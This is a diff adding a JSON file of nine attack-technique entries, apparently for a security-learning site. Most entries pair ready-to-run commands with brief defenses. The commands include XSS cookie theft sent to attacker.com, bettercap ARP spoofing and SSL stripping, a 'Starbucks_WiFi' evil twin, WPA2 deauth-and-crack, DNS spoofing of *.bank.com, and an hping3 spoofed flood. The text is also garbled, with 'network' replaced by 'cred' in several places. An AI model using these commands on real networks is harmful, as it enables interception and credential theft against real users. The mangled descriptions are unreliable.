@@ -1,0 +1,101 @@
+[
+  {
+    "id": "sessionhijack",
+    "cat": "cred",
+    "name": "Session Hijacking",
+    "diff": "medium",
+    "summary": "Taking over authenticated user sessions.",
+    "content": "<h2>Session Hijacking</h2><p>Taking over an authenticated web session by stealing or predicting session tokens.</p><h2>Cookie Theft via XSS</h2><div class=\"cmd\">fetch(\"https://attacker.com/steal?c=\"+document.cookie);<br>new Image().src = \"https://attacker.com/steal?c=\"+encodeURIComponent(document.cookie);</div><h2>Defense</h2><ul><li>HttpOnly + Secure + SameSite cookies</li><li>Regenerate session ID after login</li><li>JWT with short expiry</li></ul>",
+    "slug": "session-hijacking",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "mitm",
+    "cat": "cred",
+    "name": "Man-in-the-Middle",
+    "diff": "medium",
+    "summary": "Intercepting communications between two parties.",
+    "content": "<h2>MITM</h2><p>Attackers position themselves between two communicating parties to intercept, modify, or inject traffic.</p><h2>BetterCAP</h2><div class=\"cmd\">sudo bettercap -eval \"set arp.spoof.targets 192.168.1.100; arp.spoof on; net.sniff on\"<br>sudo bettercap -eval \"set https.proxy.sslstrip true; https.proxy on\"</div><h2>Defense</h2><ul><li>HTTPS only with HSTS</li><li>Certificate pinning</li><li>mTLS</li></ul>",
+    "slug": "man-in-the-middle",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "eviltwin",
+    "cat": "cred",
+    "name": "Evil Twin Attack",
+    "diff": "medium",
+    "summary": "Rogue Wi-Fi access point impersonating legitimate creds.",
+    "content": "<h2>Evil Twin Attack</h2><p>A rogue Wi-Fi AP mimicking a legitimate cred. Victims connect to attacker AP.</p><div class=\"cmd\">sudo airbase-ng -e \"Starbucks_WiFi\" -c 6 wlan0mon<br>sudo bettercap -eval \"set wifi.ap.ssid Free_Public_WiFi; wifi.ap on\"</div><h2>Defense</h2><ul><li>Verify AP with cred admin</li><li>Use VPN on public Wi-Fi</li><li>Disable auto-connect</li></ul>",
+    "slug": "evil-twin-attack",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "wificrack",
+    "cat": "cred",
+    "name": "Wi-Fi Cracking",
+    "diff": "medium",
+    "summary": "Breaking WEP/WPA/WPA2 wireless encryption.",
+    "content": "<h2>Wi-Fi Cracking</h2><p>Breaking wireless encryption to gain unauthorized cred access.</p><h2>WPA2 Capture & Crack</h2><div class=\"cmd\">airmon-ng start wlan0<br>airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon<br>aireplay-ng -0 2 -a AA:BB:CC:DD:EE:FF -c CLIENT_MAC wlan0mon<br>aircrack-ng -w rockyou.txt capture-01.cap</div><h2>Defense</h2><ul><li>WPA3 with SAE</li><li>20+ char passwords</li><li>Disable WPS</li></ul>",
+    "slug": "wi-fi-cracking",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "packetsniff",
+    "cat": "cred",
+    "name": "Packet Sniffing",
+    "diff": "easy",
+    "summary": "Capturing and analyzing cred traffic.",
+    "content": "<h2>Packet Sniffing</h2><p>Capturing cred packets traversing a cred interface for analysis.</p><div class=\"cmd\">tcpdump -i eth0 \"tcp port 80\" -A | grep -i \"user|pass|cookie|token\"<br>tshark -i eth0 -w capture.pcap</div><h2>Defense</h2><ul><li>Encrypt all traffic with TLS 1.3</li><li>Use VPN</li><li>HSTS preloading</li></ul>",
+    "slug": "packet-sniffing",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "arpspoof",
+    "cat": "cred",
+    "name": "ARP Spoofing",
+    "diff": "easy",
+    "summary": "Associating attacker MAC with victim IP in ARP cache.",
+    "content": "<h2>ARP Spoofing</h2><p>Associating attacker MAC with legitimate device IP, redirecting traffic.</p><div class=\"cmd\">echo 1 > /proc/sys/net/ipv4/ip_forward<br>arpspoof -i eth0 -t 192.168.1.100 192.168.1.1<br>arpspoof -i eth0 -t 192.168.1.1 192.168.1.100</div><h2>Defense</h2><ul><li>Static ARP entries</li><li>Dynamic ARP Inspection</li><li>DHCP snooping</li></ul>",
+    "slug": "arp-spoofing",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "dnsspoof",
+    "cat": "cred",
+    "name": "DNS Spoofing",
+    "diff": "medium",
+    "summary": "Redirecting DNS queries to malicious resolutions.",
+    "content": "<h2>DNS Spoofing</h2><p>Redirecting DNS queries to attacker-controlled servers.</p><div class=\"cmd\">sudo bettercap -eval \"set dns.spoof.domains *.bank.com; set dns.spoof.address 192.168.1.50; dns.spoof on\"</div><h2>Defense</h2><ul><li>DNSSEC</li><li>DNS over HTTPS (DoH)</li><li>DNS over TLS (DoT)</li></ul>",
+    "slug": "dns-spoofing",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "ipspoof",
+    "cat": "cred",
+    "name": "IP Spoofing",
+    "diff": "medium",
+    "summary": "Forging source IP address in cred packets.",
+    "content": "<h2>IP Spoofing</h2><p>Creating IP packets with a forged source IP.</p><div class=\"cmd\">from scapy.all import *<br>send(IP(src=\"10.0.0.1\", dst=\"192.168.1.100\")/ICMP())<br>hping3 -S -p 80 --flood --spoof 1.2.3.4 192.168.1.100</div><h2>Defense</h2><ul><li>Ingress/egress filtering (BCP 38)</li><li>uRPF</li></ul>",
+    "slug": "ip-spoofing",
+    "category": "cred",
+    "severity": "Medium"
+  },
+  {
+    "id": "macspoof",
+    "cat": "cred",
+    "name": "MAC Spoofing",
+    "diff": "easy",
+    "summary": "Changing MAC address to bypass cred filters.",
+    "content": "<h2>MAC Spoofing</h2><p>Changing MAC address to impersonate a device or bypass filters.</p><div class=\"cmd\"># Linux<br>sudo ip link set dev wlan0 down<br>sudo ip link set dev wlan0 address AA:BB:CC:DD:EE:FF<br>sudo ip link set dev wlan0 up<br># Windows PowerShell<br>Get-NetAdapter | Set-NetAdapter -MacAddress \"AA-BB-CC-DD-EE-FF\"</div>",
+    "slug": "mac-spoofing",
+    "category": "cred",
+    "severity": "Medium"
+  }
+]
